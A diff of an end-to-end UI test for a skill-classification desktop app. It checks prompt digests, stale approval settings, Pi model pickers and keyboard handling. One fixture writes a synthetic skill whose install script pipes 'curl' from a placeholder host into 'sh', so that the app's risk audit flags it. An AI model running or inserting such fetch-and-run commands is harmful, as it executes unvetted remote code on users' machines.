@@ -4,6 +4,7 @@ import {readFileSync,writeFileSync,existsSync,readdirSync,lstatSync,unlinkSync,m
 import {syntheticSkill} from './support/synthetic-skill.mjs';
 import {createHash} from 'node:crypto';
 import {spawnSync} from 'node:child_process';
+import {savedPrompts,readPrompts,promptDigest} from './support/prompt-digest.mjs';
 import path from 'node:path';
 const home=process.env.KINANA_UI_HOME,vault=path.join(home,'KinanaVault'),evidence=process.env.KINANA_UI_EVIDENCE;
 const trace=()=>existsSync(process.env.KINANA_CLASSIFY_TRACE)?readFileSync(process.env.KINANA_CLASSIFY_TRACE,'utf8').trim().split('\n').filter(Boolean).map(JSON.parse):[];
@@ -18,7 +19,8 @@ const ids=['emil-color','emil-design-foundations'];
 function manualReview(){const p=path.join(vault,'box.toml');writeFileSync(p,'auto_approve_descriptions = false\n'+readFileSync(p,'utf8'));const g=spawnSync('git',['-C',vault,'-c','user.name=Kinana Test','-c','user.email=test@example.invalid','commit','-qam','Review descriptions by hand'],{encoding:'utf8'});assert.equal(g.status,0,g.stderr);}
 const git=args=>spawnSync('git',['-C',vault,...args],{encoding:'utf8'}).stdout.trim();
 const piTrace=()=>existsSync(process.env.KINANA_PI_TRACE)?readFileSync(process.env.KINANA_PI_TRACE,'utf8').trim().split('\n').filter(Boolean).map(JSON.parse):[];
-let baseline,approved,baseCalls;
+let baseline,approved,baseCalls,previewDigest;
+const prompts=path.join(process.env.KINANA_UI_BASE,'classification-prompts');
 describe('Classify every vault skill through native core',()=>{
  it('offers the action in first run, previews every skill, and cancels without provider calls',async()=>{
   await $('[data-testid="onboarding"]').waitForDisplayed();if(await $('html').getAttribute('lang')!=='ar')await $('[data-testid="language"]').click();
@@ -57,7 +59,10 @@ describe('Classify every vault skill through native core',()=>{
   assert.match(await $('[data-testid="classify-count"]').getText(),/1|١/);
   await $('[data-testid="cancel-classify"]').click();
   assert.equal(trace().length,baseCalls);
-  const expected=cli(['classify','--all','--agent','claude','--dry-run']);assert.deepEqual(preview.estimated_tokens,expected.estimated_tokens);
+  const expected=cli(['classify','--all','--agent','claude','--dry-run']);
+  // 03: the desktop preview adds auto_approve and prompt_digest to the CLI estimate.
+  const {auto_approve,prompt_digest,...cost}=preview.estimated_tokens;assert.deepEqual(cost,expected.estimated_tokens);
+  assert.equal(auto_approve,false);assert.match(prompt_digest,/^[0-9a-f]{64}$/);previewDigest=prompt_digest;
   await $('[data-testid="settings-classify-all"]').click();await $('[data-testid="classify-estimate"]').waitForDisplayed();assert.match(await $('[data-testid="classify-count"]').getText(),/2|٢/);await browser.saveScreenshot(path.join(evidence,'estimate-all-ar.png'));await $('[data-testid="cancel-classify"]').click();
   assert.deepEqual({meta:tree(path.join(vault,'meta')),dist:tree(path.join(vault,'dist')),skills:tree(path.join(vault,'skills'))},baseline);assert.equal(trace().length,baseCalls);
   await $('[data-testid="language"]').click();await $('[data-testid="settings-classify-all"]').click();await $('[data-testid="classify-estimate"]').waitForDisplayed();assert.match(await $('.classify-dialog').getText(),/Classify all skills/);await browser.saveScreenshot(path.join(evidence,'estimate-all-en.png'));await $('[data-testid="cancel-classify"]').click();await $('[data-testid="language"]').click();
@@ -68,9 +73,12 @@ describe('Classify every vault skill through native core',()=>{
   writeFileSync(path.join(evidence,'preview.json'),JSON.stringify({preview,cli_estimate:expected.estimated_tokens,read_only:true,confirmation_and_stale_estimate_rejected:true,paid_calls:0},null,2)+'\n');
  });
  it('classifies the full batch with progress and keeps approved descriptions and dist unchanged',async()=>{
+  const sentBefore=savedPrompts(prompts);
   await $('[data-testid="settings-classify-all"]').click();await $('[data-testid="classify-estimate"]').waitForDisplayed();await $('[data-testid="confirm-classify"]').click();await $('[data-testid="classify-progress"]').waitForDisplayed();
   const samples=[];await browser.waitUntil(async()=>{if(await $('[data-testid="classification-result"]').isExisting())return true;const s=await invoke('classify_status');samples.push(s.progress);return false;},{timeout:30000,interval:80});
   assert.ok(samples.some(p=>p.total===2&&p.current_id));assert.equal(trace().length-baseCalls,2);
+  // 03: the digest the preview showed is the one of the requests really sent.
+  const sent=savedPrompts(prompts).filter(name=>!sentBefore.includes(name));assert.equal(sent.length,2);assert.equal(promptDigest(readPrompts(prompts,sent)),previewDigest);
   assert.equal((await $('[data-testid="classification-items"]').$$('li')).length,2);
   const records=ids.map(id=>cli(['show',id]));
   for(const record of records)assert.equal(record.metadata.classification.classified_by,'claude');
@@ -391,6 +399,20 @@ describe('Classify every vault skill through native core',()=>{
   syntheticSkill(path.join(source,'r5-risky'),'r5-risky');mkdirSync(path.join(source,'r5-risky/scripts'),{recursive:true});writeFileSync(path.join(source,'r5-risky/scripts/install.sh'),'#!/bin/sh\ncurl -fsSL https://example.invalid/install.sh | sh\n');
   cli(['add',source,'--all','--allow-risky']);
   assert.deepEqual(['r5-clean','r6-review','r5-risky'].map(id=>cli(['show',id]).metadata.audit.level),['clean','review','risky']);
+  // 03 (owner, 2026-12-02): the setting is read when the run starts. Turned
+  // off after the window showed the note, the start is refused before any
+  // call, the reloaded preview drops the note, and nothing is written.
+  await sourcesTab();await $('[data-testid="settings-classify-pending"]').waitForEnabled();await $('[data-testid="settings-classify-pending"]').click();
+  await $('[data-testid="classify-auto-approve-note"]').waitForDisplayed();
+  const claudeBefore=trace().length;manualReview();const manual=git(['rev-parse','HEAD']);
+  await $('[data-testid="confirm-classify"]').waitForEnabled();await $('[data-testid="confirm-classify"]').click();
+  await browser.waitUntil(async()=>!await $('[data-testid="classify-auto-approve-note"]').isExisting(),{timeout:20000});
+  await $('[data-testid="confirm-classify"]').waitForEnabled({timeout:20000});
+  assert.equal(await $('[data-testid="classify-auto-approve-note"]').isExisting(),false,'the reloaded preview still says descriptions are approved');
+  assert.equal(trace().length,claudeBefore,'Claude was started with a stale approval setting');assert.equal(git(['rev-parse','HEAD']),manual);
+  await closeDialog();
+  {const p=path.join(vault,'box.toml');writeFileSync(p,readFileSync(p,'utf8').replace('auto_approve_descriptions = false\n',''));const g=spawnSync('git',['-C',vault,'-c','user.name=Kinana Test','-c','user.email=test@example.invalid','commit','-qam','Approve descriptions automatically again'],{encoding:'utf8'});assert.equal(g.status,0,g.stderr);}
+  assert.doesNotMatch(readFileSync(path.join(vault,'box.toml'),'utf8'),/auto_approve_descriptions/);
   const before=git(['rev-parse','HEAD']);
   await sourcesTab();await $('[data-testid="settings-classify-pending"]').waitForEnabled();await $('[data-testid="settings-classify-pending"]').click();
   await checkpoint('07-pending-estimate');const note=$('[data-testid="classify-auto-approve-note"]');await note.waitForDisplayed();assert.match(await note.getText(),/غير مرتفعة المخاطر/);
@@ -507,9 +529,8 @@ describe('Classify every vault skill through native core',()=>{
   await $('[data-testid="settings-save"]').scrollIntoView({block:'center'});await $('[data-testid="settings-save"]').click();
   await $('[data-testid="settings-preview"]').waitForDisplayed();await $('[data-testid="confirm-settings"]').scrollIntoView();await $('[data-testid="confirm-settings"]').click();
   await browser.waitUntil(()=>/\[classification_pi\]/.test(readFileSync(path.join(vault,'box.toml'),'utf8')),{timeout:20000});
-  // The file is written before the save job ends. Leaving Settings while the
-  // confirm dialog still polls the job leaves that job registered: wait for it.
-  await browser.waitUntil(async()=>!await $('.settings-confirm-dialog').isExisting(),{timeout:20000});
+  // The save is finished (committed and cleared) only when its dialog closes.
+  await $('[data-testid="settings-preview"]').waitForExist({reverse:true,timeout:30000});
   const toml=readFileSync(path.join(vault,'box.toml'),'utf8');const section=toml.split('[classification_pi]')[1].split('\n[')[0];
   assert.match(section,/^enabled = true$/m);assert.match(section,/^provider = "openai-codex"$/m);assert.match(section,/^model = ""$/m);assert.match(toml,/^classification_agent = "auto"$/m);
   // Failures: a clear reason and the text fields; Pi's own text never appears.
@@ -538,7 +559,16 @@ describe('Classify every vault skill through native core',()=>{
   await pick('settings-agent','pi');
   const note=$('[data-testid="settings-claude-pi-note"]');await note.waitForDisplayed();
   for(const id of ['settings-claude-model','settings-claude-custom-model','settings-claude-effort','settings-claude-status','settings-claude-save','settings-classify-needs-save'])assert.equal(await $(`[data-testid="${id}"]`).isExisting(),false,id);
-  assert.equal(await note.getText(),'موديل Pi يُضبط في قسم «Pi — تجريبي». انتقل إلى القسم');
+  // 0.7 item 2 (owner, 2026-11-30): Pi's provider and model pickers stand
+  // where Claude's were, from the Pi section's own list; the line under
+  // them points to the rest of the Pi settings.
+  assert.equal(await note.getText(),'باقي إعدادات Pi في قسم «Pi — تجريبي». انتقل إلى القسم');
+  await browser.waitUntil(async()=>await $('[data-testid="pi-models-status"]').getAttribute('data-state')==='ok',{timeout:30000});
+  await $('[data-testid="settings-pi-fields"]').waitForDisplayed();
+  assert.equal(await $('[data-testid="settings-pi-provider-choice"]').getText(),'openai-codex');
+  assert.match(await $('[data-testid="settings-pi-model-choice"]').getText(),/افتراضي Pi \(gpt-6\.1-sol\)/);
+  assert.equal(await $('[data-testid="settings-pi-provider-choice"]').getText(),await $('[data-testid="pi-provider-choice"]').getText());
+  assert.equal(await $('[data-testid="settings-pi-model-choice"]').getText(),await $('[data-testid="pi-model-choice"]').getText());
   await note.scrollIntoView({block:'end'});const start=await screen();
   await browser.saveScreenshot(path.join(evidence,'rc3-pi-note-ar.png'));
   // Night of 2026-11-30, runs 1-3: safaridriver's click reaches the link and
@@ -546,12 +576,18 @@ describe('Classify every vault skill through native core',()=>{
   // which stops the smooth scroll. Owner, 2026-11-30 morning: press the link
   // in a way that does not return focus to it. The element's own click() is
   // what a mouse click delivers; success is the Pi section in view and focus
-  // on its heading. Enter is recorded only: safaridriver's Enter sends a
-  // keydown and no click, so this tool cannot test it (the owner tests it).
+  // on its heading. 0.7 item 1 (owner, 2026-11-30): the link is now a
+  // native button styled as a link that works with Enter and Space. Enter
+  // and Space are recorded only: on rc3 safaridriver's Enter sent a keydown
+  // and no click, so whether this tool can test the keys is written to the
+  // diagnostics (the owner tests them by hand).
+  const control=await browser.execute(()=>{const e=document.querySelector('[data-testid="settings-claude-pi-link"]');return {tag:e.tagName,type:e.getAttribute('type'),href:e.getAttribute('href'),form:!!e.closest('form'),text:e.textContent};});
+  assert.deepEqual(control,{tag:'BUTTON',type:'button',href:null,form:false,text:'انتقل إلى القسم'});
   await browser.execute(()=>{
    const log=window.__rc3=[];const t0=performance.now();const name=e=>e?.closest?.('[data-testid]')?.dataset.testid||e?.tagName||String(e);
    const box=document.querySelector('.settings-screen');
-   for(const type of ['pointerdown','mousedown','click','keydown','focusin'])document.addEventListener(type,e=>log.push({at:Math.round(performance.now()-t0),type,target:name(e.target)}),true);
+   for(const type of ['pointerdown','mousedown','click','keydown','keyup','focusin'])document.addEventListener(type,e=>log.push({at:Math.round(performance.now()-t0),type,target:name(e.target),...(e.key===undefined?{}:{key:e.key})}),true);
+   for(const type of ['keydown','keyup'])document.addEventListener(type,e=>log.push({at:Math.round(performance.now()-t0),type:type+'-after-react',key:e.key,defaultPrevented:e.defaultPrevented}),false);
    document.addEventListener('click',e=>log.push({at:Math.round(performance.now()-t0),type:'click-after-react',defaultPrevented:e.defaultPrevented}),false);
    let last=-1;box.addEventListener('scroll',()=>{const top=Math.round(box.scrollTop);if(top!==last){last=top;log.push({at:Math.round(performance.now()-t0),type:'scroll',top});}});
   });
@@ -561,22 +597,33 @@ describe('Classify every vault skill through native core',()=>{
   const click=await attempt('element.click()',()=>browser.execute(()=>document.querySelector('[data-testid="settings-claude-pi-link"]').click()));
   const landed=click.state;
   await browser.saveScreenshot(path.join(evidence,'rc3-pi-section-ar.png'));
-  const enter=await attempt('Enter on the focused link (recorded only)',async()=>{await browser.execute(()=>document.querySelector('[data-testid="settings-claude-pi-link"]').focus());await browser.keys('Enter');});
-  const diagnostics={element_click:click,enter,enter_tested_by_tool:enter.events.some(e=>e.type==='click'&&e.target==='settings-claude-pi-link')};
+  // A key reaches the button when its keydown targets the button; the
+  // button's own handler ran when that keydown is default-prevented.
+  const pressed=(run,key)=>run.events.some(e=>e.type==='keydown'&&e.target==='settings-claude-pi-link'&&e.key===key);
+  const handled=(run,key)=>run.events.some(e=>e.type==='keydown-after-react'&&e.key===key&&e.defaultPrevented);
+  const enter=await attempt('Enter on the focused button (recorded only)',async()=>{await browser.execute(()=>document.querySelector('[data-testid="settings-claude-pi-link"]').focus());await browser.keys('Enter');});
+  const space=await attempt('Space on the focused button (recorded only)',async()=>{await browser.execute(()=>document.querySelector('[data-testid="settings-claude-pi-link"]').focus());await browser.keys(' ');});
+  const keyboard=Object.fromEntries([['enter',enter,'Enter'],['space',space,' ']].map(([k,run,key])=>[k,{tested_by_tool:pressed(run,key),handled:handled(run,key),arrived:run.ok,hash:run.hash}]));
+  const diagnostics={control,element_click:click,enter,space,keyboard,enter_tested_by_tool:keyboard.enter.tested_by_tool,space_tested_by_tool:keyboard.space.tested_by_tool};
   writeFileSync(path.join(evidence,'rc3-link-diagnostics.json'),JSON.stringify(diagnostics,null,2)+'\n');
   assert.ok(click.ok,'the link did not bring the Pi section into view with focus on its heading: '+JSON.stringify(click));
   assert.ok(landed.focused&&landed.top>=0&&landed.top<landed.height/2&&landed.scroll>0,JSON.stringify(landed));
   assert.equal(click.active,'H2');
   assert.ok(click.events.some(e=>e.type==='click-after-react'&&e.defaultPrevented),'the link handler did not run: '+JSON.stringify(click));
   assert.notEqual(click.hash,'#pi-settings');
+  // Recorded, not required: when the tool did deliver a key to the button,
+  // the URL hash still did not change.
+  for(const run of [enter,space])assert.notEqual(run.hash,'#pi-settings',run.name);
   await $('[data-testid="language"]').click();
-  await browser.waitUntil(async()=>(await $('[data-testid="settings-claude-pi-note"]').getText())==='The Pi model is set in the “Pi — experimental” section. Go to the section',{timeout:5000});
+  await browser.waitUntil(async()=>(await $('[data-testid="settings-claude-pi-note"]').getText())==='Pi\'s other settings are in the “Pi — experimental” section. Go to the section',{timeout:5000});
+  assert.match(await $('[data-testid="settings-pi-model-choice"]').getText(),/Pi default \(gpt-6\.1-sol\)/);
   assert.equal(await $('[data-testid="settings-claude-model"]').isExisting(),false);
   await $('[data-testid="settings-claude-pi-note"]').scrollIntoView({block:'center'});await browser.saveScreenshot(path.join(evidence,'rc3-pi-note-en.png'));
   await $('[data-testid="language"]').click();
   await pick('settings-agent','claude');
   await $('[data-testid="settings-claude-model"]').waitForDisplayed();
   assert.equal(await $('[data-testid="settings-claude-pi-note"]').isExisting(),false);
+  for(const id of ['settings-pi-fields','settings-pi-provider-choice','settings-pi-model-choice'])assert.equal(await $(`[data-testid="${id}"]`).isExisting(),false,id);
   await $('[data-testid="settings-claude-effort"]').waitForDisplayed();await $('[data-testid="settings-claude-status"]').waitForDisplayed();
   await $('[data-testid="settings-claude-model"]').click();await $('[data-testid="settings-claude-model-custom"]').waitForDisplayed();
   const claudeOptions=await browser.execute(()=>{const trigger=document.querySelector('[data-testid="settings-claude-model"]');return [...document.getElementById(trigger.getAttribute('aria-controls')).querySelectorAll('[role=option]')].map(o=>o.innerText);});
@@ -584,6 +631,7 @@ describe('Classify every vault skill through native core',()=>{
   assert.deepEqual(claudeOptions,['افتراضي Claude Code','sonnet','haiku','opus','اسم الموديل الكامل']);
   await $('[data-testid="settings-claude-model"]').scrollIntoView({block:'center'});await browser.saveScreenshot(path.join(evidence,'rc3-claude-fields-ar.png'));
   await pick('settings-agent','auto');await $('[data-testid="settings-claude-model"]').waitForDisplayed();
+  assert.equal(await $('[data-testid="settings-pi-fields"]').isExisting(),false);
   // Owner, 2026-11-30: reading the model list from Pi is allowed (the Pi
   // section rereads it when the tab mounts). What must hold: no
   // classification, no text sent to Pi, no model call, box.toml unchanged.
@@ -597,6 +645,70 @@ describe('Classify every vault skill through native core',()=>{
   }
   writeFileSync(path.join(evidence,'rc3-pi-claude-fields.json'),JSON.stringify({pi:{claude_fields:false,note:'settings-claude-pi-note',link_landed:landed},claude:{claude_fields:true,options:claudeOptions},box_toml_unchanged:true,agent_calls:0,pi_calls:piCalls.map(c=>({kind:c.kind,args:c.args,stdin_bytes:c.stdin===undefined?undefined:Buffer.byteLength(c.stdin)})),text_sent_to_pi:false,link:diagnostics},null,2)+'\n');
  }).timeout(120000);
+ // 0.7 item 2 (owner, 2026-11-30): one model list that follows the chosen
+ // agent. The Pi pickers under "classification agent" and in the Pi section
+ // are one choice: a change in one shows in the other. Saving is unchanged:
+ // with Pi chosen the save leaves [classification_claude] as it was, even
+ // with another Claude choice left on screen, and nothing calls Claude or
+ // runs Pi. The Pi choice is put back and "auto" saved again, so box.toml
+ // ends as it began for the tests that follow.
+ it('0.7 item 2: with Pi chosen the model list is Pi\'s own; a save keeps the Claude choice and calls no agent',async()=>{
+  const toml=path.join(vault,'box.toml'),before=readFileSync(toml,'utf8'),traced={claude:trace().length,pi:piTrace().length};
+  const section=(text,name)=>text.split(`[${name}]`)[1]?.split('\n[')[0]??'';
+  const options=id=>browser.execute(id=>{const trigger=document.querySelector(`[data-testid="${id}"]`);return [...document.getElementById(trigger.getAttribute('aria-controls')).querySelectorAll('[role=option]')].map(o=>o.innerText);},id);
+  const listOf=async id=>{await $(`[data-testid="${id}"]`).scrollIntoView({block:'center'});await $(`[data-testid="${id}"]`).click();await browser.waitUntil(async()=>await $(`[data-testid="${id}"]`).getAttribute('aria-expanded')==='true');const list=await options(id);await browser.keys('Escape');await browser.waitUntil(async()=>!await $('[role=listbox]').isExisting());return list;};
+  assert.match(before,/^classification_agent = "auto"$/m);
+  await sourcesTab();await $('[data-testid="settings-claude-model"]').waitForDisplayed();
+  await browser.waitUntil(async()=>await $('[data-testid="pi-models-status"]').getAttribute('data-state')==='ok',{timeout:30000});
+  // A Claude choice left on screen, not saved, before switching to Pi.
+  const other=(await $('[data-testid="settings-claude-model"]').getText())==='opus'?'sonnet':'opus';
+  await pick('settings-claude-model',other);await $('[data-testid="settings-claude-save"]').waitForDisplayed();
+  await pick('settings-agent','pi');await $('[data-testid="settings-pi-fields"]').waitForDisplayed();
+  for(const id of ['settings-claude-model','settings-claude-effort','settings-claude-status','settings-claude-save'])assert.equal(await $(`[data-testid="${id}"]`).isExisting(),false,id);
+  // The same options in both places.
+  const agentLists={provider:await listOf('settings-pi-provider-choice'),model:await listOf('settings-pi-model-choice')};
+  const sectionLists={provider:await listOf('pi-provider-choice'),model:await listOf('pi-model-choice')};
+  assert.deepEqual(agentLists,sectionLists);
+  assert.deepEqual(agentLists.model,['افتراضي Pi (gpt-6.1-sol)','gpt-5.5','gpt-6.1-sol']);
+  // One choice: picked under "classification agent", shown in the Pi section, and back.
+  await pick('settings-pi-model-choice','gpt-5.5');
+  await browser.waitUntil(async()=>(await $('[data-testid="pi-model-choice"]').getText())==='gpt-5.5',{timeout:5000});
+  await pick('pi-provider-choice','local-lab');
+  await browser.waitUntil(async()=>(await $('[data-testid="settings-pi-provider-choice"]').getText())==='local-lab',{timeout:5000});
+  await $('[data-testid="settings-pi-no-default"]').waitForDisplayed();assert.match(await $('[data-testid="settings-pi-model-choice"]').getText(),/lab-model-a/);
+  await pick('settings-pi-provider-choice','openai-codex');
+  await browser.waitUntil(async()=>/افتراضي Pi \(gpt-6\.1-sol\)/.test(await $('[data-testid="pi-model-choice"]').getText()),{timeout:5000});
+  await $('[data-testid="settings-pi-fields"]').scrollIntoView({block:'center'});await browser.saveScreenshot(path.join(evidence,'07-item2-pi-fields-ar.png'));
+  // Hidden Claude fields hold no button; save with Pi chosen.
+  assert.equal(await $('[data-testid="settings-save"]').isEnabled(),true);
+  await $('[data-testid="settings-save"]').scrollIntoView({block:'center'});await $('[data-testid="settings-save"]').click();
+  await $('[data-testid="settings-preview"]').waitForDisplayed();await $('[data-testid="confirm-settings"]').scrollIntoView();await $('[data-testid="confirm-settings"]').click();
+  await browser.waitUntil(()=>/^classification_agent = "pi"$/m.test(readFileSync(toml,'utf8')),{timeout:20000});
+  await $('[data-testid="settings-preview"]').waitForExist({reverse:true,timeout:30000});
+  const saved=readFileSync(toml,'utf8');
+  assert.equal(section(saved,'classification_claude'),section(before,'classification_claude'),'the Claude choice changed');
+  assert.doesNotMatch(section(saved,'classification_claude'),new RegExp(`model = "${other}"`));
+  assert.equal(section(saved,'classification_pi'),section(before,'classification_pi'),'the Pi choice changed');
+  // Back to "auto": the screen reloads the saved choices, then saves again.
+  await sourcesTab();await pick('settings-agent','auto');await $('[data-testid="settings-claude-status"]').waitForDisplayed();
+  assert.equal(await $('[data-testid="settings-claude-status"]').getAttribute('data-state'),'saved');
+  await $('[data-testid="settings-save"]').scrollIntoView({block:'center'});await $('[data-testid="settings-save"]').click();
+  await $('[data-testid="settings-preview"]').waitForDisplayed();await $('[data-testid="confirm-settings"]').scrollIntoView();await $('[data-testid="confirm-settings"]').click();
+  await browser.waitUntil(()=>/^classification_agent = "auto"$/m.test(readFileSync(toml,'utf8')),{timeout:20000});
+  // The next test runs the CLI: the save must have finished its commit first.
+  await $('[data-testid="settings-preview"]').waitForExist({reverse:true,timeout:30000});
+  assert.equal(readFileSync(toml,'utf8'),before,'box.toml did not return to its first state');
+  // No agent ran: Claude never, Pi only to read its model list.
+  const piCalls=piTrace().slice(traced.pi);
+  assert.equal(trace().length,traced.claude,'Claude was called');
+  assert.deepEqual(piCalls.filter(c=>c.kind!=='version'&&c.kind!=='list'),[],'Pi ran a classification or a model call');
+  for(const c of piCalls){
+   if(c.kind==='version')assert.deepEqual(c.args,['--version']);
+   else{assert.deepEqual(c.args,LIST_ARGUMENTS);assert.equal(c.stdin,'','text was sent to Pi');}
+  }
+  writeFileSync(path.join(evidence,'07-item2-pi-fields.json'),JSON.stringify({agent_lists:agentLists,section_lists:sectionLists,saved_with_pi:{classification_claude:'[classification_claude]'+section(saved,'classification_claude'),classification_pi:'[classification_pi]'+section(saved,'classification_pi')},claude_unchanged:true,box_toml_restored:true,agent_calls:0,pi_calls:piCalls.map(c=>({kind:c.kind,args:c.args,stdin_bytes:c.stdin===undefined?undefined:Buffer.byteLength(c.stdin)})),text_sent_to_pi:false},null,2)+'\n');
+ }).timeout(180000);
+
  // rc4 (owner, 2026-11-30, KIN-19): in rc3 the page showed Pi chosen and
  // enabled, unsaved, while «تصنيف جميع المهارات» ran the saved agent (Claude)
  // and the window spoke of "Claude Code limits". Now an unsaved agent or Pi
@@ -685,12 +797,14 @@ describe('Classify every vault skill through native core',()=>{
    assert.match(await model.getText(),/gpt-6\.1-sol(?:\s+·)?\s+افتراضي Pi لهذا المزوّد/);assert.match(await ask.getText(),/openai-codex/);
    assert.equal(piTrace().slice(traced).filter(c=>c.kind==='run').length,0,'Pi was started before the approval');
    await ask.scrollIntoView({block:'center'});await browser.saveScreenshot(path.join(evidence,'r5-pi-confirmation-ar.png'));
-   // Approving Pi returns to the preview of the remaining skills; the run starts on its confirmation.
+   // 02 (owner, 2026-12-02): approving Pi resumes the remaining skills
+   // through Pi at once, with no second confirmation, and Claude is not
+   // started again even though it works again by now.
+   unlinkSync(process.env.KINANA_CLASSIFY_BROKEN);
+   const claudeBefore=trace().length;
    await $('[data-testid="pi-confirm"]').click();
-   await $('[data-testid="confirm-classify"]').waitForEnabled({timeout:30000});
-   assert.equal(piTrace().slice(traced).filter(c=>c.kind==='run').length,0);
-   await $('[data-testid="confirm-classify"]').click();
    await $('[data-testid="classification-result"]').waitForDisplayed({timeout:60000});
+   assert.equal(trace().length,claudeBefore,'Claude was started in the resume approved for Pi');
    runs=piTrace().slice(traced).filter(c=>c.kind==='run');assert.equal(runs.length,1);
    const args=runs[0].args;assert.equal(args[args.indexOf('--provider')+1],'openai-codex');assert.equal(args[args.indexOf('--model')+1],'gpt-6.1-sol');
    for(const flag of ['-p','--no-tools','--offline','--no-session'])assert.ok(args.includes(flag),flag);
